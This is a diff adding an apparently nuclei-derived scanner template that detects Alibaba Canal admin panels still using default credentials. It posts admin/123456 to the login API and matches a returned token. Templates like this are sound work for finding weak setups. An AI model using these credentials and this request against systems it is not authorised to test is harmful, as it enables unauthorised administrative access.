@@ -1,0 +1,45 @@
+id: canal-default-login
+name: Alibaba Canal Default Login
+author: pdteam
+severity: high
+description: An Alibaba Canal default login was discovered.
+tags:
+- canal
+- alibaba
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/alibaba/canal/wiki/ClientAdapter
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/v1/user/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{user}}","password":"{{pass}}"}'
+  attack: pitchfork
+  payloads:
+    user:
+    - admin
+    pass:
+    - '123456'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - data":{"token"
+    - '"code":20000'
